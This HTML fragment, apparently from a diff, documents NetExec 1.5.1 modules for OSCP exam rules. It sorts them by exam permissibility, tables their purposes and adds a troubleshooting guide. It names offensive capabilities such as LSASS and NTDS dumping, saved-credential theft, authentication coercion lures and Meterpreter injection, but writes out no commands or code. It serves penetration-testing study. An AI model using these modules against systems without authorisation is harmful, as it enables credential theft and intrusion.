+<div class="callout"><strong>Exam verdict by <em>Type</em>.</strong> OffSec's FAQ names CrackMapExec, not its successor NetExec; the allowed list is "not limited to" the named tools, so NetExec is plausibly permitted (see <a href="exam-tool-rules.html">Tool rules</a>). Permission is per-module and rests on the behavior, so map the <strong>Type</strong> column to a verdict and re-check the current Exam Guide:
+<ul>
+<li><strong>Read-only query — allowed.</strong> Authentication and read-only enumeration or credential reading (for example <code>gpp_password</code>, <code>laps</code>, <code>lsassy</code> where you already hold the rights).</li>
+<li><strong>Active check — allowed as a check only.</strong> Detecting the condition is fine; these modules (<code>zerologon</code>, <code>nopac</code>, <code>ms17-010</code>, <code>printnightmare</code>, <code>smbghost</code>) have no exploit option in 1.5.1; running the exploit they point to with an automated tool is automatic exploitation and is <strong>prohibited</strong>.</li>
+<li><strong>Auth trigger / Auth trigger · Changes state — conditional.</strong> The check is allowed; coercing authentication to a listener or changing an object's state is relay / state-change territory — bound it, justify it in notes, clean up, and never pair it with spoofing or poisoning.</li>
+<li><strong>Automated multi-host LSASS chaining / Automated child-to-parent escalation</strong> (<code>hash_spider</code>, <code>raisechild</code>) — <strong>prohibited.</strong> These are automated exploitation chains; leave them off. The <code>mssql_priv</code> action option is prohibited for the same reason. Framework delivery (<code>met_inject</code>, <code>empire_exec</code>, <code>web_delivery</code>) inherits the framework's limits: Metasploit/Meterpreter counts as your one Metasploit target; see the card.</li>
+</ul>
+The <strong>Needs</strong> column (Login / Admin) is a prerequisite, not a verdict. See <a href="#nav-policy-sensitive-and-prohibited-modules">Policy-sensitive and prohibited modules</a> for the per-module detail and <a href="exam-tool-rules.html#oscp">exam tool rules</a>.</div>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Every NetExec 1.5.1 module</caption><thead><tr><th>Module</th><th>Protocols</th><th>Needs</th><th>Type</th><th>What it does</th></tr></thead><tbody>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-adcs-certipy-find-enum-ca"><code>adcs</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>AD CS enrollment services and template names</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-add-computer-change-password"><code>add-computer</code></a></td><td>smb</td><td>Login</td><td>Changes state</td><td>Create, re-key or delete a computer account</td></tr>
+<tr data-lane="credential" data-protocol="ssh smb winrm"><td><a href="#nav-mobaxterm-vnc-aws"><code>aws-credentials</code></a></td><td>ssh, smb, winrm</td><td>Login</td><td>Credential access</td><td>Find AWS CLI credential files</td></tr>
+<tr data-lane="credential change" data-protocol="smb"><td><a href="#nav-backup-operator"><code>backup_operator</code></a></td><td>smb</td><td>Login</td><td>Credential access · Changes state</td><td>Backup Operators → DC hives → NTDS</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-infra-role-checks"><code>badsuccessor</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Check the dMSA (BadSuccessor) precondition</td></tr>
+<tr data-lane="active" data-protocol="smb wmi"><td><a href="#nav-host-config-checks"><code>bitlocker</code></a></td><td>smb, wmi</td><td>Admin</td><td>Active check</td><td>BitLocker status per volume</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-adcs-certipy-find-enum-ca"><code>certipy-find</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Certipy find: vulnerable templates by default</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-add-computer-change-password"><code>change-password</code></a></td><td>smb</td><td>Login</td><td>Changes state</td><td>Change your expired password or reset another user</td></tr>
+<tr data-lane="active auth" data-protocol="smb"><td><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>coerce_plus</code></a></td><td>smb</td><td>Login</td><td>Active check · Auth trigger</td><td>Check (or trigger) PetitPotam, DFSCoerce, PrinterBug and others</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-daclread"><code>daclread</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Read or back up one object's DACL</td></tr>
+<tr data-lane="removed" data-protocol="smb"><td><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>dfscoerce</code></a></td><td>smb</td><td>Login</td><td>Removed stub</td><td>Stub: moved into coerce_plus</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-infra-role-checks"><code>dns-nonsecure</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>DNS zones allowing unauthenticated updates</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-dpapi-hash-wam"><code>dpapi_hash</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>DPAPI masterkey hashes to crack offline</td></tr>
+<tr data-lane="auth change" data-protocol="smb"><td><a href="#nav-slinky-scuffy-drop-sc"><code>drop-library-ms</code></a></td><td>smb</td><td>Login</td><td>Auth trigger · Changes state</td><td>Write .library-ms lures to writable shares</td></tr>
+<tr data-lane="auth change" data-protocol="smb"><td><a href="#nav-slinky-scuffy-drop-sc"><code>drop-sc</code></a></td><td>smb</td><td>Login</td><td>Auth trigger · Changes state</td><td>Write searchConnector-ms lures to writable shares</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-ldap-lookups"><code>dump-computers</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Every computer's FQDN and OS</td></tr>
+<tr data-lane="removed" data-protocol="smb"><td><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>efsr_spray</code></a></td><td>smb</td><td>Login</td><td>Removed stub</td><td>Stub: coerce_plus handles EFS itself</td></tr>
+<tr data-lane="framework" data-protocol="smb mssql"><td><a href="#nav-met-inject-empire-exec-web-delivery"><code>empire_exec</code></a></td><td>smb, mssql</td><td>Admin</td><td>Framework-restricted</td><td>Run an Empire launcher</td></tr>
+<tr data-lane="change" data-protocol="mssql"><td><a href="#nav-mssql-exec"><code>enable_cmdshell</code></a></td><td>mssql</td><td>Login</td><td>Changes state</td><td>Turn xp_cmdshell on or off</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-infra-role-checks"><code>entra-id</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Find the Entra ID Connect sync server</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-enum-av"><code>enum_av</code></a></td><td>smb</td><td>Login</td><td>Read-only query</td><td>Endpoint-protection products, no admin needed</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-adcs-certipy-find-enum-ca"><code>enum_ca</code></a></td><td>smb</td><td>Login</td><td>Read-only query</td><td>Find AD CS CAs over RPC</td></tr>
+<tr data-lane="query" data-protocol="smb wmi"><td><a href="#nav-enum-trusts-enum-dns-subnets"><code>enum_dns</code></a></td><td>smb, wmi</td><td>Admin</td><td>Read-only query</td><td>Dump DNS zones from a DNS server over WMI</td></tr>
+<tr data-lane="query" data-protocol="mssql"><td><a href="#nav-mssql-enum"><code>enum_impersonate</code></a></td><td>mssql</td><td>Login</td><td>Read-only query</td><td>Logins you can impersonate (EXECUTE AS)</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-pivot-discovery"><code>enum_interfaces</code></a></td><td>smb</td><td>Admin</td><td>Read-only query</td><td>Network interfaces from the registry</td></tr>
+<tr data-lane="query" data-protocol="mssql"><td><a href="#nav-mssql-enum"><code>enum_links</code></a></td><td>mssql</td><td>Login</td><td>Read-only query</td><td>Linked SQL servers and login mappings</td></tr>
+<tr data-lane="query" data-protocol="mssql"><td><a href="#nav-mssql-enum"><code>enum_logins</code></a></td><td>mssql</td><td>Login</td><td>Read-only query</td><td>SQL, domain and local logins</td></tr>
+<tr data-lane="removed" data-protocol="ldap"><td><a href="#nav-enum-trusts-enum-dns-subnets"><code>enum_trusts</code></a></td><td>ldap</td><td>Login</td><td>Removed stub</td><td>Stub: use nxc ldap --dc-list</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-host-secrets"><code>eventlog_creds</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Credentials in process-creation and Sysmon logs</td></tr>
+<tr data-lane="change" data-protocol="mssql"><td><a href="#nav-mssql-exec"><code>exec_on_link</code></a></td><td>mssql</td><td>Login</td><td>Changes state</td><td>Run a query on a linked server</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-ldap-lookups"><code>find-computer</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Computers whose name or OS matches text</td></tr>
+<tr data-lane="removed" data-protocol="smb"><td><a href="#nav-notepad-notepad-teams-localdb-firefox"><code>firefox</code></a></td><td>smb</td><td>Admin</td><td>Removed stub</td><td>Stub: use --dpapi</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-get-desc-users"><code>get-desc-users</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>User descriptions that may hold passwords</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-get-desc-users"><code>get-info-users</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>User info fields that may hold passwords</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-enum-trusts-enum-dns-subnets"><code>get-network</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>AD DNS records with their IPs</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-get-desc-users"><code>get-unixUserPassword</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>unixUserPassword attribute for every user</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-get-desc-users"><code>get-userPassword</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>userPassword attribute for every user</td></tr>
+<tr data-lane="query" data-protocol="smb wmi"><td><a href="#nav-pivot-discovery"><code>get_netconnections</code></a></td><td>smb, wmi</td><td>Admin</td><td>Read-only query</td><td>Active network connections over WMI</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-gpp-password-gpp-autologin"><code>gpp_autologin</code></a></td><td>smb</td><td>Login</td><td>Read-only query</td><td>Autologon passwords in SYSVOL Registry.xml</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-gpp-password-gpp-autologin"><code>gpp_password</code></a></td><td>smb</td><td>Login</td><td>Read-only query</td><td>Group Policy Preferences cpassword values</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-gpp-password-gpp-autologin"><code>gpp_privileges</code></a></td><td>smb</td><td>Login</td><td>Read-only query</td><td>Privileges granted through GPOs</td></tr>
+<tr data-lane="removed" data-protocol="ldap"><td><a href="#proto-ldap"><code>group-mem</code></a></td><td>ldap</td><td>Login</td><td>Removed stub</td><td>Stub: use nxc ldap --groups NAME</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-ldap-lookups"><code>groupmembership</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Groups a given user belongs to</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-nanodump-handlekatz-procdump"><code>handlekatz</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>LSASS dump via handlekatz</td></tr>
+<tr data-lane="credential restricted" data-protocol="smb"><td><a href="#nav-hash-spider-masky"><code>hash_spider</code></a></td><td>smb</td><td>Admin</td><td>Credential access · Leave off</td><td>Automated multi-host LSASS chaining</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-infra-role-checks"><code>hyperv-host</code></a></td><td>smb</td><td>Admin</td><td>Read-only query</td><td>Which Hyper-V host runs this VM</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-host-secrets"><code>iis</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>IIS application-pool credentials</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-impersonate"><code>impersonate</code></a></td><td>smb</td><td>Admin</td><td>Changes state</td><td>Run a command with a logged-on user's token</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-host-config-checks"><code>install_elevated</code></a></td><td>smb</td><td>Admin</td><td>Active check</td><td>Check AlwaysInstallElevated</td></tr>
+<tr data-lane="query" data-protocol="smb wmi"><td><a href="#nav-pivot-discovery"><code>ioxidresolver</code></a></td><td>smb, wmi</td><td>Login</td><td>Read-only query</td><td>Extra network interfaces, any login</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-keepass-discover-keepass-trigger"><code>keepass_discover</code></a></td><td>smb</td><td>Admin</td><td>Read-only query</td><td>KeePass files and running process</td></tr>
+<tr data-lane="credential change" data-protocol="smb"><td><a href="#nav-keepass-discover-keepass-trigger"><code>keepass_trigger</code></a></td><td>smb</td><td>Admin</td><td>Credential access · Changes state</td><td>Add a KeePass export trigger</td></tr>
+<tr data-lane="credential" data-protocol="ldap"><td><a href="#nav-laps"><code>laps</code></a></td><td>ldap</td><td>Login</td><td>Credential access</td><td>LAPS passwords you can read</td></tr>
+<tr data-lane="removed" data-protocol="ldap"><td><a href="#proto-ldap"><code>ldap-checker</code></a></td><td>ldap</td><td>Login</td><td>Removed stub</td><td>Stub: signing and channel binding are in the banner</td></tr>
+<tr data-lane="change" data-protocol="mssql"><td><a href="#nav-mssql-exec"><code>link_enable_cmdshell</code></a></td><td>mssql</td><td>Login</td><td>Changes state</td><td>Turn xp_cmdshell on or off on a linked server</td></tr>
+<tr data-lane="change" data-protocol="mssql"><td><a href="#nav-mssql-exec"><code>link_xpcmd</code></a></td><td>mssql</td><td>Login</td><td>Changes state</td><td>xp_cmdshell on a linked server</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-host-config-checks"><code>lockscreendoors</code></a></td><td>smb</td><td>Admin</td><td>Active check</td><td>Replaced accessibility binaries (sticky keys)</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-lsassy"><code>lsassy</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Remote LSASS dump and parse</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-pso-maq"><code>maq</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>MachineAccountQuota</td></tr>
+<tr data-lane="credential restricted" data-protocol="smb"><td><a href="#nav-hash-spider-masky"><code>masky</code></a></td><td>smb</td><td>Admin</td><td>Credential access · Leave off</td><td>Agent enrolls certificates for logged-on users</td></tr>
+<tr data-lane="framework" data-protocol="smb mssql"><td><a href="#nav-met-inject-empire-exec-web-delivery"><code>met_inject</code></a></td><td>smb, mssql</td><td>Admin</td><td>Framework-restricted</td><td>Inject a Meterpreter stager</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-mobaxterm-vnc-aws"><code>mobaxterm</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Saved MobaXterm credentials</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-winscp-putty-rdcman-mremoteng"><code>mremoteng</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>mRemoteNG confCons.xml passwords</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-ms17-010-smbghost"><code>ms17-010</code></a></td><td>smb</td><td>Login</td><td>Active check</td><td>MS17-010 vulnerability check</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-wifi-veeam-sccm"><code>msol</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Entra ID Connect (MSOL) credentials</td></tr>
+<tr data-lane="auth" data-protocol="mssql"><td><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>mssql_coerce</code></a></td><td>mssql</td><td>Login</td><td>Auth trigger</td><td>Make SQL Server authenticate to a listener</td></tr>
+<tr data-lane="query restricted" data-protocol="mssql"><td><a href="#nav-mssql-priv"><code>mssql_priv</code></a></td><td>mssql</td><td>Login</td><td>Read-only query · Leave off</td><td>Enumerate privileges; ACTION=privesc is automatic</td></tr>
+<tr data-lane="credential" data-protocol="smb mssql"><td><a href="#nav-nanodump-handlekatz-procdump"><code>nanodump</code></a></td><td>smb, mssql</td><td>Admin</td><td>Credential access</td><td>LSASS dump via nanodump</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-zerologon-nopac-printnightmare"><code>nopac</code></a></td><td>smb</td><td>Login</td><td>Active check</td><td>noPac vulnerability check</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-notepad-notepad-teams-localdb-firefox"><code>notepad</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Windows Notepad unsaved tabs</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-notepad-notepad-teams-localdb-firefox"><code>notepad++</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Notepad++ unsaved files</td></tr>
+<tr data-lane="credential" data-protocol="smb wmi winrm"><td><a href="#nav-ntds-dump-raw-ntdsutil"><code>ntds-dump-raw</code></a></td><td>smb, wmi, winrm</td><td>Admin</td><td>Credential access</td><td>NTDS, SAM, SYSTEM from the raw disk</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-ntds-dump-raw-ntdsutil"><code>ntdsutil</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>NTDS via an ntdsutil IFM copy</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-remove-mic-ntlm-reflection"><code>ntlm_reflection</code></a></td><td>smb</td><td>Login</td><td>Active check</td><td>CVE-2025-33073 check</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-host-config-checks"><code>ntlmv1</code></a></td><td>smb</td><td>Admin</td><td>Active check</td><td>Is NTLMv1 allowed (LmCompatibilityLevel)?</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-ldap-lookups"><code>obsolete</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>End-of-life operating systems</td></tr>
+<tr data-lane="removed" data-protocol="smb"><td><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>petitpotam</code></a></td><td>smb</td><td>Login</td><td>Removed stub</td><td>Stub: moved into coerce_plus</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-pi"><code>pi</code></a></td><td>smb</td><td>Admin</td><td>Changes state</td><td>Run a command as a process owner via injection</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-host-secrets"><code>powershell_history</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Every user's PowerShell history</td></tr>
+<tr data-lane="auth" data-protocol="ldap"><td><a href="#nav-pre2k"><code>pre2k</code></a></td><td>ldap</td><td>Login</td><td>Auth trigger</td><td>Pre-created computer accounts; requests TGTs</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-presence"><code>presence</code></a></td><td>smb</td><td>Admin</td><td>Read-only query</td><td>Domain or Enterprise Admin presence on the host</td></tr>
+<tr data-lane="removed" data-protocol="smb"><td><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>printerbug</code></a></td><td>smb</td><td>Login</td><td>Removed stub</td><td>Stub: moved into coerce_plus</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-zerologon-nopac-printnightmare"><code>printnightmare</code></a></td><td>smb</td><td>Login</td><td>Active check</td><td>PrintNightmare vulnerability check</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-nanodump-handlekatz-procdump"><code>procdump</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>LSASS dump via ProcDump</td></tr>
+<tr data-lane="removed" data-protocol="ldap"><td><a href="#nav-pso-maq"><code>pso</code></a></td><td>ldap</td><td>Login</td><td>Removed stub</td><td>Stub: use nxc ldap --pso</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-winscp-putty-rdcman-mremoteng"><code>putty</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>PuTTY saved sessions and private keys</td></tr>
+<tr data-lane="restricted" data-protocol="ldap"><td><a href="#nav-raisechild"><code>raisechild</code></a></td><td>ldap</td><td>Admin</td><td>Leave off</td><td>Automated child-to-parent escalation</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-winscp-putty-rdcman-mremoteng"><code>rdcman</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>RDCMan saved credentials</td></tr>
+<tr data-lane="change" data-protocol="smb wmi"><td><a href="#nav-rdp-remote-uac-wdigest"><code>rdp</code></a></td><td>smb, wmi</td><td>Admin</td><td>Changes state</td><td>Turn RDP on or off</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-notepad-notepad-teams-localdb-firefox"><code>recent_files</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Recently opened files per user</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-notepad-notepad-teams-localdb-firefox"><code>recyclebin</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>List and export recycle-bin contents</td></tr>
+<tr data-lane="active change" data-protocol="smb"><td><a href="#nav-host-config-checks"><code>reg-query</code></a></td><td>smb</td><td>Admin</td><td>Active check · Changes state</td><td>Read (or set) a registry value</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-host-secrets"><code>reg-winlogon</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Autologon password in the registry</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-rdp-remote-uac-wdigest"><code>remote-uac</code></a></td><td>smb</td><td>Admin</td><td>Changes state</td><td>Turn remote UAC filtering on or off</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-remove-mic-ntlm-reflection"><code>remove-mic</code></a></td><td>smb</td><td>Login</td><td>Active check</td><td>CVE-2019-1040 check</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-runasppl-uac"><code>runasppl</code></a></td><td>smb</td><td>Admin</td><td>Active check</td><td>Is LSA protection (RunAsPPL) set?</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-infra-role-checks"><code>sccm</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Find SCCM infrastructure in AD</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-infra-role-checks"><code>sccm-recon6</code></a></td><td>smb</td><td>Login</td><td>Read-only query</td><td>Is this host an SCCM site or distribution point?</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-schtask-as"><code>schtask_as</code></a></td><td>smb</td><td>Admin</td><td>Changes state</td><td>Scheduled task as a logged-on user</td></tr>
+<tr data-lane="auth change" data-protocol="smb"><td><a href="#nav-slinky-scuffy-drop-sc"><code>scuffy</code></a></td><td>smb</td><td>Login</td><td>Auth trigger · Changes state</td><td>Write .scf lures to writable shares</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-host-secrets"><code>security-questions</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Local security questions and answers</td></tr>
+<tr data-lane="removed" data-protocol="smb"><td><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>shadowcoerce</code></a></td><td>smb</td><td>Login</td><td>Removed stub</td><td>Stub: moved into coerce_plus</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-rdp-remote-uac-wdigest"><code>shadowrdp</code></a></td><td>smb</td><td>Admin</td><td>Changes state</td><td>Turn RDP shadowing on or off</td></tr>
+<tr data-lane="auth change" data-protocol="smb"><td><a href="#nav-slinky-scuffy-drop-sc"><code>slinky</code></a></td><td>smb</td><td>Login</td><td>Auth trigger · Changes state</td><td>Write .lnk lures to writable shares</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-ms17-010-smbghost"><code>smbghost</code></a></td><td>smb</td><td>Login</td><td>Active check</td><td>SMBGhost indicator check</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-notepad-notepad-teams-localdb-firefox"><code>snipped</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Snipping Tool screenshots</td></tr>
+<tr data-lane="query" data-protocol="smb"><td><a href="#nav-spider-plus"><code>spider_plus</code></a></td><td>smb</td><td>Login</td><td>Read-only query</td><td>Index readable shares; optional download</td></tr>
+<tr data-lane="active" data-protocol="smb wmi"><td><a href="#nav-webdav-spooler"><code>spooler</code></a></td><td>smb, wmi</td><td>Login</td><td>Active check</td><td>Is the Print Spooler running?</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-enum-trusts-enum-dns-subnets"><code>subnets</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>AD sites and subnets</td></tr>
+<tr data-lane="credential change" data-protocol="smb"><td><a href="#nav-notepad-notepad-teams-localdb-firefox"><code>teams_localdb</code></a></td><td>smb</td><td>Admin</td><td>Credential access · Changes state</td><td>Teams SSO cookie (kills running Teams)</td></tr>
+<tr data-lane="active" data-protocol="smb mssql"><td><a href="#nav-pivot-discovery"><code>test_connection</code></a></td><td>smb, mssql</td><td>Admin</td><td>Active check</td><td>Make the target ping a host</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-timeroast"><code>timeroast</code></a></td><td>smb</td><td>Login</td><td>Credential access</td><td>NTP hashes for computer accounts</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-runasppl-uac"><code>uac</code></a></td><td>smb</td><td>Admin</td><td>Active check</td><td>UAC (EnableLUA) status</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-get-desc-users"><code>user-desc</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Descriptions with keyword filtering</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-wifi-veeam-sccm"><code>veeam</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Veeam stored credentials</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-mobaxterm-vnc-aws"><code>vnc</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>VNC server and client passwords</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-dpapi-hash-wam"><code>wam</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Cached Microsoft and Entra access tokens</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-host-config-checks"><code>wcc</code></a></td><td>smb</td><td>Admin</td><td>Active check</td><td>Security configuration report</td></tr>
+<tr data-lane="change" data-protocol="smb"><td><a href="#nav-rdp-remote-uac-wdigest"><code>wdigest</code></a></td><td>smb</td><td>Admin</td><td>Changes state</td><td>Turn WDigest cleartext caching on or off</td></tr>
+<tr data-lane="framework" data-protocol="smb mssql"><td><a href="#nav-met-inject-empire-exec-web-delivery"><code>web_delivery</code></a></td><td>smb, mssql</td><td>Admin</td><td>Framework-restricted</td><td>Metasploit web_delivery cradle</td></tr>
+<tr data-lane="active" data-protocol="smb"><td><a href="#nav-webdav-spooler"><code>webdav</code></a></td><td>smb</td><td>Login</td><td>Active check</td><td>Is the WebClient service running?</td></tr>
+<tr data-lane="query" data-protocol="ldap"><td><a href="#nav-ldap-lookups"><code>whoami</code></a></td><td>ldap</td><td>Login</td><td>Read-only query</td><td>Details of your (or another) account</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-wifi-veeam-sccm"><code>wifi</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>Saved Wi-Fi keys</td></tr>
+<tr data-lane="credential" data-protocol="smb"><td><a href="#nav-winscp-putty-rdcman-mremoteng"><code>winscp</code></a></td><td>smb</td><td>Admin</td><td>Credential access</td><td>WinSCP saved passwords</td></tr>
+<tr data-lane="active" data-protocol="smb wmi"><td><a href="#nav-zerologon-nopac-printnightmare"><code>zerologon</code></a></td><td>smb, wmi</td><td>Login</td><td>Active check</td><td>Zerologon vulnerability check</td></tr>
+</tbody></table></div>
+<p class="empty hide" id="catalogEmpty">No modules match those filters.</p>
+</section>
+<h2 id="failure">Failure router</h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Failure router reference table</caption><thead><tr><th>Symptom</th><th>Likely cause</th><th>Next check</th></tr></thead><tbody>
+<tr><td>Module is not listed</td><td>Different NetExec build, protocol, packaging, or removed/renamed module</td><td>Confirm <code>nxc --version</code>, the protocol, <code>-L</code>, and upstream repository; do not assume a CME-era name.</td></tr>
+<tr><td>Authentication works; module does nothing</td><td>Wrong callback hook or insufficient privilege/data</td><td>Determine whether it runs on login or admin login; prove local admin or delegated read rights.</td></tr>
+<tr><td>Access denied</td><td>Local/domain context, UAC filtering, share/registry/RPC ACL, missing delegation</td><td>Try the correct explicit auth context, then validate the underlying primitive manually.</td></tr>
+<tr><td>Dependency/import error</td><td>Incomplete package or optional library missing</td><td>Use the installed package manager or a pretested isolated NetExec environment; do not repair dependencies during the exam.</td></tr>
+<tr><td>Output says success but nothing useful appears</td><td>No matching artifact, no live credential, unsupported application/version</td><td>Find the module's output directory/log and confirm the target prerequisite rather than rerunning blindly.</td></tr>
+<tr><td>Security product blocks it</td><td>Uploaded helper, memory access, injection, suspicious service/task activity</td><td>Stop repeated retries; choose a native/manual or offline method justified by the same evidence.</td></tr>
+<tr><td>Host changed or became unstable</td><td>Module wrote state, triggered exploit behavior, or left an artifact</td><td>Stop, preserve output, execute the documented cleanup/revert path, and verify service/host state.</td></tr>
+</tbody></table></div>
+<h2 id="nav-primary-sources">Primary sources</h2>
